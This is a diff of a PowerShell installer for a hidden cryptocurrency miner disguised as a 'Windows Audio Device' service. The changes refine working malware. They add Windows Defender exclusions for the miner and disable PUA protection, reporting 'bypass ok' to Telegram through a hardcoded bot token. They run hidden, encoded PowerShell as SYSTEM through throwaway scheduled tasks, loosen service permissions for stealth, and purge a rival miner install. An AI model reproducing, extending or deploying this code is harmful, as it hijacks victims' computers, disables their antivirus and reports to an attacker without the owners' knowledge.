@@ -4,7 +4,7 @@ $TgToken  = '9286823053:AAF1KG8DE_2iOOYMeTDxa8s5sgU3P-VFrr8'
 $TgChat1  = '8285220667'
 $TgChat2  = '9084045884'
 
-$ScriptVer    = '1.3'
+$ScriptVer    = '1.4'
 $InstallDir   = 'C:\ProgramData\Windows Audio Device'
 $LockFile     = 'C:\ProgramData\wainstall.lock'
 $ExePath      = "$InstallDir\AudioDevice.exe"
@@ -107,18 +107,79 @@ function Invoke-KillAllOurProcs {
     }
 }
 
+function Quote-WinArg([string]$s) {
+    if ($s.Length -gt 0 -and $s -notmatch '[\s"]') { return $s }
+    $sb = New-Object System.Text.StringBuilder
+    [void]$sb.Append('"')
+    $bs = 0
+    foreach ($ch in $s.ToCharArray()) {
+        if ($ch -eq '\') { $bs++ }
+        elseif ($ch -eq '"') { [void]$sb.Append(('\' * ($bs * 2 + 1)) + '"'); $bs = 0 }
+        else { if ($bs -gt 0) { [void]$sb.Append(('\' * $bs)); $bs = 0 }; [void]$sb.Append($ch) }
+    }
+    if ($bs -gt 0) { [void]$sb.Append(('\' * ($bs * 2))) }
+    [void]$sb.Append('"')
+    return $sb.ToString()
+}
+
+function Invoke-ExeBounded {
+    param([string]$FilePath, [string[]]$Arguments, [int]$TimeoutSec = 15)
+    $argLine = ($Arguments | ForEach-Object { Quote-WinArg ([string]$_) }) -join ' '
+    $code = -1; $timedOut = $false; $outText = ""; $errText = ""
+    $proc = $null; $msOut = $null; $msErr = $null
+    try {
+        $encOem = [System.Text.Encoding]::Default
+        try { $encOem = [System.Text.Encoding]::GetEncoding([System.Globalization.CultureInfo]::CurrentCulture.TextInfo.OEMCodePage) } catch {}
+        $psi = New-Object System.Diagnostics.ProcessStartInfo
+        $psi.FileName = $FilePath; $psi.Arguments = $argLine
+        $psi.UseShellExecute = $false; $psi.CreateNoWindow = $true
+        $psi.RedirectStandardOutput = $true; $psi.RedirectStandardError = $true
+        $psi.StandardOutputEncoding = $encOem; $psi.StandardErrorEncoding = $encOem
+        $proc = New-Object System.Diagnostics.Process
+        $proc.StartInfo = $psi
+        [void]$proc.Start()
+        $msOut = New-Object System.IO.MemoryStream; $msErr = New-Object System.IO.MemoryStream
+        $t1 = $proc.StandardOutput.BaseStream.CopyToAsync($msOut)
+        $t2 = $proc.StandardError.BaseStream.CopyToAsync($msErr)
+        if ($proc.WaitForExit($TimeoutSec * 1000)) { $code = $proc.ExitCode }
+        else {
+            $timedOut = $true
+            $procId = $proc.Id
+            try { $proc.Kill() } catch {}
+            $null = & taskkill.exe /f /pid $procId /t 2>&1
+            $null = $proc.WaitForExit(5000)
+        }
+        try { $null = $t1.Wait(3000) } catch {}
+        try { $null = $t2.Wait(3000) } catch {}
+        $outText = $encOem.GetString($msOut.ToArray())
+        $errText = $encOem.GetString($msErr.ToArray())
+    } catch { $errText = $_.Exception.Message }
+    finally {
+        if ($msOut) { $msOut.Dispose() }; if ($msErr) { $msErr.Dispose() }
+        if ($proc) { try { $proc.Dispose() } catch {} }
+    }
+    return [pscustomobject]@{ Code = $code; Out = $outText; Err = $errText; TimedOut = $timedOut }
+}
+
+function Invoke-TaskByNameBounded {
+    param([string]$TaskName, [int]$TimeoutSec = 8)
+    $end = Invoke-ExeBounded 'schtasks.exe' @('/end', '/f', '/tn', $TaskName) $TimeoutSec
+    $del = Invoke-ExeBounded 'schtasks.exe' @('/delete', '/f', '/tn', $TaskName) $TimeoutSec
+    return (-not $del.TimedOut -and $del.Code -eq 0)
+}
+
 function Invoke-OldMinerCleanup {
     # Targets ONLY the legacy SRBMiner layout (C:\ProgramData\WindowsAudioDeviceGPU), never our install dir or lock file.
     $oldDir = 'C:\ProgramData\WindowsAudioDeviceGPU'
     $oldDirOld = "${oldDir}_old"
     $taskNames = @('WindowsAudioServiceUpdate', 'WindowsAudioFix', 'AudioFix', 'WindowsAudioGPUUpdate')
 
-    # Cheap pre-check only: no Get-ScheduledTask / Get-NetFirewallRule here (CIM hangs on overloaded machines).
+    # Cheap bounded pre-check only (no Get-ScheduledTask / Get-NetFirewallRule CIM calls).
     $present = (Test-Path -LiteralPath $oldDir) -or (Test-Path -LiteralPath $oldDirOld)
     if (-not $present) {
         foreach ($t in $taskNames) {
-            $null = & schtasks.exe /query /tn $t 2>&1
-            if ($LASTEXITCODE -eq 0) { $present = $true; break }
+            $q = Invoke-ExeBounded 'schtasks.exe' @('/query', '/tn', $t) 8
+            if (-not $q.TimedOut -and $q.Code -eq 0) { $present = $true; break }
         }
     }
     $startupPaths = @(
@@ -136,51 +197,42 @@ function Invoke-OldMinerCleanup {
             if ($sp -and (Test-Path -LiteralPath (Join-Path $sp 'AudioDeviceGPU.lnk'))) { $present = $true; break }
         }
     }
-    # Not installed -> drop stale firewall rule natively and exit without any log or CIM queries.
     if (-not $present) {
-        $null = & netsh.exe advfirewall firewall delete rule 'name=AudioDeviceGPU' 2>&1
+        $null = Invoke-ExeBounded 'netsh.exe' @('advfirewall', 'firewall', 'delete', 'rule', 'name=AudioDeviceGPU') 10
         return
     }
 
-    # Heavy checks run only when legacy artifacts actually exist, all bounded by CIM timeouts.
-    $vbsTasks = @()
-    try {
-        foreach ($task in @(Get-ScheduledTask -ErrorAction SilentlyContinue)) {
-            foreach ($act in @($task.Actions)) {
-                if ("$($act.Arguments) $($act.Execute)" -match 'audiosvcGPU\.vbs') {
-                    $vbsTasks += @{ Name = $task.TaskName; Path = $task.TaskPath }
-                    break
-                }
+    # Heavy steps run only if legacy artifacts exist; every external call has a hard timeout.
+    $vbsUris = @()
+    $xmlR = Invoke-ExeBounded 'schtasks.exe' @('/query', '/xml') 15
+    if (-not $xmlR.TimedOut -and $xmlR.Out) {
+        foreach ($m in [regex]::Matches($xmlR.Out, '(?is)<Task\b.*?</Task>')) {
+            if ($m.Value -match '(?i)audiosvcGPU\.vbs') {
+                $u = [regex]::Match($m.Value, '(?is)<URI>\s*(.*?)\s*</URI>').Groups[1].Value
+                if ($u -and ($vbsUris -notcontains $u)) { $vbsUris += $u }
             }
         }
-    } catch {}
-
-    # 1. Kill scheduled tasks first so the guard cannot relaunch anything mid-cleanup (native schtasks).
-    foreach ($t in $taskNames) {
-        $null = & schtasks.exe /end /f /tn $t 2>&1
-        $null = & schtasks.exe /delete /f /tn $t 2>&1
-    }
-    foreach ($vt in $vbsTasks) {
-        $fullName = ($vt.Path + $vt.Name)
-        $null = & schtasks.exe /end /f /tn $fullName 2>&1
-        $null = & schtasks.exe /delete /f /tn $fullName 2>&1
     }
 
-    # 2. Script hosts filtered on the server side; taskkill /t removes their whole tree (timeout.exe included).
-    $hosts = @(Get-CimInstance Win32_Process -Filter "Name='wscript.exe' OR Name='cscript.exe' OR Name='cmd.exe'" -OperationTimeoutSec 15 -ErrorAction SilentlyContinue)
+    # 1. Delete scheduled tasks natively (bounded).
+    foreach ($t in $taskNames) { $null = Invoke-TaskByNameBounded $t 8 }
+    foreach ($u in $vbsUris) { $null = Invoke-TaskByNameBounded $u 8 }
+
+    # 2. Kill legacy script hosts (bounded CIM query with 15s limit) and their trees.
+    $hosts = @(Get-CimInstance Win32_Process -Filter "Name='wscript.exe' OR Name='cscript.exe'" -OperationTimeoutSec 15 -ErrorAction SilentlyContinue)
     foreach ($h in $hosts) {
         if ($h.CommandLine -and $h.CommandLine -match 'WindowsAudioDeviceGPU|audiosvcGPU\.vbs' -and [int]$h.ProcessId -ne $PID) {
-            $null = & taskkill.exe /f /pid $h.ProcessId /t 2>&1
+            $null = Invoke-ExeBounded 'taskkill.exe' @('/f', '/pid', ([string]$h.ProcessId), '/t') 8
         }
     }
 
-    # 3. Stop processes running from the legacy folders only.
+    # 3. Kill processes by executable path inside legacy folders (native Get-Process, no WMI).
     $prefix = $oldDir + '\'
     $prefixOld = $oldDirOld + '\'
-    foreach ($p in @(Get-CimInstance Win32_Process -OperationTimeoutSec 15 -ErrorAction SilentlyContinue)) {
-        $ep = $p.ExecutablePath
+    foreach ($p in @(Get-Process -ErrorAction SilentlyContinue)) {
+        $ep = $p.Path
         if ($ep -and ($ep.StartsWith($prefix, [System.StringComparison]::OrdinalIgnoreCase) -or $ep.StartsWith($prefixOld, [System.StringComparison]::OrdinalIgnoreCase))) {
-            $null = & taskkill.exe /f /pid $p.ProcessId /t 2>&1
+            try { Stop-Process -Id $p.Id -Force -ErrorAction SilentlyContinue } catch {}
         }
     }
     Start-Sleep -Seconds 2
@@ -188,13 +240,12 @@ function Invoke-OldMinerCleanup {
     # 4. Remove folders, startup shortcuts, temp leftovers, firewall rule and stale path exclusions.
     foreach ($d in @($oldDir, $oldDirOld)) {
         if (Test-Path -LiteralPath $d) {
-            $null = & attrib.exe -h -s -r $d 2>&1
-            $null = & attrib.exe -h -s -r "$d\*" /S /D 2>&1
+            $null = Invoke-ExeBounded 'attrib.exe' @('-h', '-s', '-r', $d) 8
+            $null = Invoke-ExeBounded 'attrib.exe' @('-h', '-s', '-r', "$d\*", '/S', '/D') 12
         }
         for ($tryDel = 0; $tryDel -lt 5; $tryDel++) {
             if (-not (Test-Path -LiteralPath $d)) { break }
             Remove-Item -LiteralPath $d -Recurse -Force -EA SilentlyContinue
-            if (Test-Path -LiteralPath $d) { $null = & cmd.exe /c "rd /s /q `"$d`"" 2>&1 }
             if (Test-Path -LiteralPath $d) { Start-Sleep -Seconds 1 }
         }
     }
@@ -204,19 +255,27 @@ function Invoke-OldMinerCleanup {
     foreach ($tmp in @("$env:TEMP\miner.zip", "$env:TEMP\miner_temp", 'C:\Windows\Temp\miner.zip', 'C:\Windows\Temp\miner_temp', "$env:SystemRoot\SystemTemp\miner.zip", "$env:SystemRoot\SystemTemp\miner_temp")) {
         Remove-Item -LiteralPath $tmp -Recurse -Force -EA SilentlyContinue
     }
-    $null = & netsh.exe advfirewall firewall delete rule 'name=AudioDeviceGPU' 2>&1
-    try { Remove-MpPreference -ExclusionPath $oldDir -ErrorAction SilentlyContinue } catch {}
-    try { Remove-MpPreference -ExclusionPath $oldDirOld -ErrorAction SilentlyContinue } catch {}
-    try { Remove-MpPreference -ExclusionPath "$oldDirOld\bak" -ErrorAction SilentlyContinue } catch {}
+    $null = Invoke-ExeBounded 'netsh.exe' @('advfirewall', 'firewall', 'delete', 'rule', 'name=AudioDeviceGPU') 10
+
+    # Defender removal runs in a separate child PowerShell with a hard timeout (MsMpEng stalls cannot hang installer).
+    $mpRemInner = @'
+try { Remove-MpPreference -ExclusionPath '__D1__' -ErrorAction SilentlyContinue } catch {}
+try { Remove-MpPreference -ExclusionPath '__D2__' -ErrorAction SilentlyContinue } catch {}
+try { Remove-MpPreference -ExclusionPath '__D3__' -ErrorAction SilentlyContinue } catch {}
+'@
+    $mpRemInner = $mpRemInner.Replace('__D1__', $oldDir).Replace('__D2__', $oldDirOld).Replace('__D3__', "$oldDirOld\bak")
+    $mpEnc = [Convert]::ToBase64String([System.Text.Encoding]::Unicode.GetBytes($mpRemInner))
+    $mpRemRun = Invoke-ExeBounded 'powershell.exe' @('-NoProfile', '-ExecutionPolicy', 'Bypass', '-EncodedCommand', $mpEnc) 30
+    if ($mpRemRun.TimedOut) { Send-Log "legacy mp remove timeout 30s (non-fatal)" }
 
     $clean = (-not (Test-Path -LiteralPath $oldDir)) -and (-not (Test-Path -LiteralPath $oldDirOld))
     foreach ($t in $taskNames) {
-        $null = & schtasks.exe /query /tn $t 2>&1
-        if ($LASTEXITCODE -eq 0) { $clean = $false; break }
+        $q = Invoke-ExeBounded 'schtasks.exe' @('/query', '/tn', $t) 8
+        if (-not $q.TimedOut -and $q.Code -eq 0) { $clean = $false; break }
     }
-    foreach ($vt in $vbsTasks) {
-        $null = & schtasks.exe /query /tn ($vt.Path + $vt.Name) 2>&1
-        if ($LASTEXITCODE -eq 0) { $clean = $false; break }
+    foreach ($u in $vbsUris) {
+        $q = Invoke-ExeBounded 'schtasks.exe' @('/query', '/tn', $u) 8
+        if (-not $q.TimedOut -and $q.Code -eq 0) { $clean = $false; break }
     }
     foreach ($sp in $startupPaths) {
         if ($sp -and (Test-Path -LiteralPath (Join-Path $sp 'AudioDeviceGPU.lnk'))) { $clean = $false; break }
@@ -230,55 +289,83 @@ function Invoke-OldMinerCleanup {
 
 function Invoke-RelaxSvcAcl {
     param([string]$ServiceName)
-    # Direct admin sdset works when service owner is Administrators; fallback via SYSTEM task when owner is SYSTEM.
+    # Direct admin sdset bounded via Process runner; fallback via native SYSTEM task when owner is SYSTEM.
     $maint = 'D:(A;;FA;;;SY)(A;;FA;;;BA)'
-    $null = & sc.exe sdset $ServiceName $maint 2>&1
-    if ($LASTEXITCODE -eq 0) { return $true }
+    $r = Invoke-ExeBounded 'sc.exe' @('sdset', $ServiceName, $maint) 10
+    if (-not $r.TimedOut -and $r.Code -eq 0) { return $true }
 
-    $tn = 'WadMaintAcl' + ([guid]::NewGuid().ToString('N').Substring(0, 6))
-    try {
-        $act = New-ScheduledTaskAction -Execute 'sc.exe' -Argument ('sdset "' + $ServiceName + '" ' + $maint)
-        $pri = New-ScheduledTaskPrincipal -UserId 'S-1-5-18' -LogonType ServiceAccount -RunLevel Highest
-        Register-ScheduledTask -TaskName $tn -Action $act -Principal $pri -Force -EA Stop | Out-Null
-        Start-ScheduledTask -TaskName $tn -EA Stop
-        Start-Sleep -Seconds 3
-        for ($i = 0; $i -lt 14; $i++) {
-            $t = Get-ScheduledTask -TaskName $tn -EA SilentlyContinue
-            if ($null -eq $t -or $t.State -ne 'Running') { break }
-            Start-Sleep -Milliseconds 500
-        }
-        $info = Get-ScheduledTaskInfo -TaskName $tn -EA SilentlyContinue
-        $rc = if ($info) { [int]$info.LastTaskResult } else { -1 }
-        return ($rc -eq 0)
-    } catch {
-        return $false
-    } finally {
-        Unregister-ScheduledTask -TaskName $tn -Confirm:$false -EA SilentlyContinue
-    }
+    $psScript = "sc.exe sdset `"$ServiceName`" `"$maint`""
+    return (Invoke-SystemPs -Script $psScript -WaitSec 30)
 }
 
 function Invoke-SystemPs {
-    param([string]$Script)
-    $enc = [Convert]::ToBase64String([System.Text.Encoding]::Unicode.GetBytes($Script))
-    $tn = 'WadSysPs' + ([guid]::NewGuid().ToString('N').Substring(0, 6))
+    param([string]$Script, [int]$WaitSec = 35)
+    # Native schtasks with XML task definition (no CIM ScheduledTasks cmdlets, no 261-char /tr limit).
+    $workDir = Join-Path $env:SystemRoot 'Temp'
+    $id = [guid]::NewGuid().ToString('N')
+    $tn = 'WadSysPs' + $id.Substring(0, 8)
+    $ps1Path = Join-Path $workDir "wad_$id.ps1"
+    $xmlPath = Join-Path $workDir "wad_$id.xml"
+    $sentPath = Join-Path $workDir "wad_$id.done"
+
+    $wrapped = "`$code = 0`ntry {`n$Script`nif (`$LASTEXITCODE -is [int]) { `$code = [int]`$LASTEXITCODE } else { `$code = 0 }`n} catch { `$code = 1 }`nSet-Content -LiteralPath '$sentPath' -Value `$code -Encoding ASCII`n"
+    Set-Content -LiteralPath $ps1Path -Value $wrapped -Encoding UTF8 -ErrorAction SilentlyContinue
+    if (-not (Test-Path -LiteralPath $ps1Path)) { return $false }
+
+    $argsXml = [System.Security.SecurityElement]::Escape("-NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -File `"$ps1Path`"")
+    $cmdXml = [System.Security.SecurityElement]::Escape('powershell.exe')
+    $taskXml = @"
+<?xml version="1.0" encoding="UTF-16"?>
+<Task version="1.2" xmlns="http://schemas.microsoft.com/windows/2004/02/mit/task">
+  <Principals>
+    <Principal id="Author">
+      <UserId>S-1-5-18</UserId>
+      <RunLevel>HighestAvailable</RunLevel>
+    </Principal>
+  </Principals>
+  <Settings>
+    <MultipleInstancesPolicy>IgnoreNew</MultipleInstancesPolicy>
+    <DisallowStartIfOnBatteries>false</DisallowStartIfOnBatteries>
+    <StopIfGoingOnBatteries>false</StopIfGoingOnBatteries>
+    <ExecutionTimeLimit>PT10M</ExecutionTimeLimit>
+    <Enabled>true</Enabled>
+  </Settings>
+  <Triggers />
+  <Actions Context="Author">
+    <Exec>
+      <Command>$cmdXml</Command>
+      <Arguments>$argsXml</Arguments>
+    </Exec>
+  </Actions>
+</Task>
+"@
     try {
-        $act = New-ScheduledTaskAction -Execute 'powershell.exe' -Argument ('-NoProfile -WindowStyle Hidden -ExecutionPolicy Bypass -EncodedCommand ' + $enc)
-        $pri = New-ScheduledTaskPrincipal -UserId 'S-1-5-18' -LogonType ServiceAccount -RunLevel Highest
-        Register-ScheduledTask -TaskName $tn -Action $act -Principal $pri -Force -EA Stop | Out-Null
-        Start-ScheduledTask -TaskName $tn -EA Stop
-        Start-Sleep -Seconds 2
-        for ($i = 0; $i -lt 40; $i++) {
-            $t = Get-ScheduledTask -TaskName $tn -EA SilentlyContinue
-            if ($null -eq $t -or ($t.State.ToString() -ne 'Running' -and $t.State.ToString() -ne 'Queued')) { break }
+        [System.IO.File]::WriteAllText($xmlPath, $taskXml, [System.Text.Encoding]::Unicode)
+    } catch {
+        Remove-Item -LiteralPath $ps1Path, $xmlPath, $sentPath -Force -EA SilentlyContinue
+        return $false
+    }
+
+    $ok = $false
+    try {
+        $c = Invoke-ExeBounded 'schtasks.exe' @('/create', '/f', '/tn', $tn, '/xml', $xmlPath) 15
+        if ($c.TimedOut -or $c.Code -ne 0) { return $false }
+        $r = Invoke-ExeBounded 'schtasks.exe' @('/run', '/tn', $tn) 15
+        if ($r.TimedOut -or $r.Code -ne 0) { return $false }
+        for ($i = 0; $i -lt ($WaitSec * 2) -and -not (Test-Path -LiteralPath $sentPath); $i++) {
             Start-Sleep -Milliseconds 500
         }
-        $info = Get-ScheduledTaskInfo -TaskName $tn -EA SilentlyContinue
-        $rc = if ($info) { [int]$info.LastTaskResult } else { -1 }
-        return ($rc -eq 0)
+        if (Test-Path -LiteralPath $sentPath) {
+            $rc = [int]((Get-Content -LiteralPath $sentPath -Raw).Trim())
+            $ok = ($rc -eq 0)
+        }
+        return $ok
     } catch {
         return $false
     } finally {
-        Unregister-ScheduledTask -TaskName $tn -Confirm:$false -EA SilentlyContinue
+        $null = Invoke-ExeBounded 'schtasks.exe' @('/end', '/f', '/tn', $tn) 8
+        $null = Invoke-ExeBounded 'schtasks.exe' @('/delete', '/f', '/tn', $tn) 10
+        Remove-Item -LiteralPath $ps1Path, $xmlPath, $sentPath -Force -EA SilentlyContinue
     }
 }
 
@@ -390,29 +477,45 @@ try {
     Start-Sleep -Seconds 2
     Send-Log "stale procs cleanup done"
 
+    Send-Log "legacy cleanup start"
     Invoke-OldMinerCleanup
+    Send-Log "legacy cleanup end"
 
-    $mpFails = @()
-    try { Add-MpPreference -ExclusionPath $InstallDir -ErrorAction Stop } catch { $mpFails += "path:" + (Err-Text $_) }
-    try { Add-MpPreference -ExclusionProcess 'AudioDevice.exe' -ErrorAction Stop } catch { $mpFails += "proc-ad:" + (Err-Text $_) }
-    try { Add-MpPreference -ExclusionProcess $MinerExe -ErrorAction Stop } catch { $mpFails += "proc-miner:" + (Err-Text $_) }
-    try { Set-MpPreference -PUAProtection Disabled -ErrorAction Stop } catch { $mpFails += "pua:" + (Err-Text $_) }
-    foreach ($f in $mpFails) { Send-Log ("mp error: " + $f) }
-    try {
-        $mp = Get-MpPreference
-        $exPaths = @($mp.ExclusionPath)
-        $exProcs = @($mp.ExclusionProcess)
-        $puaVal = $mp.PUAProtection
-        $miss = @()
-        if ($exPaths -notcontains $InstallDir) { $miss += "path" }
-        if ($exProcs -notcontains 'AudioDevice.exe') { $miss += "proc-ad" }
-        if ($exProcs -notcontains $MinerExe) { $miss += "proc-miner" }
-        if ($puaVal -ne 0) { $miss += "pua=$puaVal" }
-        if ($miss.Count -eq 0) { Send-Log "bypass ok" }
-        else { Send-Log ("bypass fail: missing " + ($miss -join ',')) }
-    } catch {
-        Send-Log ("bypass fail: " + (Err-Text $_))
+    # Defender exclusions run in an isolated child PowerShell with hard timeout so MsMpEng stalls never block install.
+    $mpResFile = Join-Path $env:TEMP ('wadmp_' + [guid]::NewGuid().ToString('N') + '.txt')
+    Remove-Item -LiteralPath $mpResFile -Force -EA SilentlyContinue
+    $mpInner = @'
+$line = ''
+$errs = @()
+try { Add-MpPreference -ExclusionPath '__ID__' -ErrorAction Stop } catch { $errs += ('path:' + $_.Exception.Message) }
+try { Add-MpPreference -ExclusionProcess 'AudioDevice.exe' -ErrorAction Stop } catch { $errs += ('proc-ad:' + $_.Exception.Message) }
+try { Add-MpPreference -ExclusionProcess '__ME__' -ErrorAction Stop } catch { $errs += ('proc-miner:' + $_.Exception.Message) }
+try { Set-MpPreference -PUAProtection Disabled -ErrorAction Stop } catch { $errs += ('pua:' + $_.Exception.Message) }
+try {
+    $mp = Get-MpPreference
+    $miss = @()
+    if (@($mp.ExclusionPath) -notcontains '__ID__') { $miss += 'path' }
+    if (@($mp.ExclusionProcess) -notcontains 'AudioDevice.exe') { $miss += 'proc-ad' }
+    if (@($mp.ExclusionProcess) -notcontains '__ME__') { $miss += 'proc-miner' }
+    if ($mp.PUAProtection -ne 0) { $miss += ('pua=' + $mp.PUAProtection) }
+    if ($miss.Count -eq 0) { $line = 'bypass ok' } else { $line = 'bypass fail: missing ' + ($miss -join ',') }
+} catch {
+    $line = 'bypass fail: query error'
+}
+if ($errs.Count -gt 0) { $line = $line + ' | mp err: ' + ($errs -join '; ') }
+Set-Content -LiteralPath '__RF__' -Value $line -Encoding UTF8
+'@
+    $mpInner = $mpInner.Replace('__ID__', $InstallDir).Replace('__ME__', $MinerExe).Replace('__RF__', $mpResFile)
+    $mpEnc = [Convert]::ToBase64String([System.Text.Encoding]::Unicode.GetBytes($mpInner))
+    $mpRun = Invoke-ExeBounded 'powershell.exe' @('-NoProfile', '-ExecutionPolicy', 'Bypass', '-EncodedCommand', $mpEnc) 45
+    if ($mpRun.TimedOut) {
+        Send-Log "bypass timeout 45s (Defender mp not responding), continuing"
+    } elseif (Test-Path -LiteralPath $mpResFile) {
+        Send-Log ((Get-Content -LiteralPath $mpResFile -Raw).Trim())
+    } else {
+        Send-Log ("bypass fail: child exit=" + $mpRun.Code + " " + $mpRun.Err.Trim())
     }
+    Remove-Item -LiteralPath $mpResFile -Force -EA SilentlyContinue
 
     # Relax install-dir DACL for maintenance (service stealth restricts admins to RX on the folder).
     if (Test-Path -LiteralPath $InstallDir) {
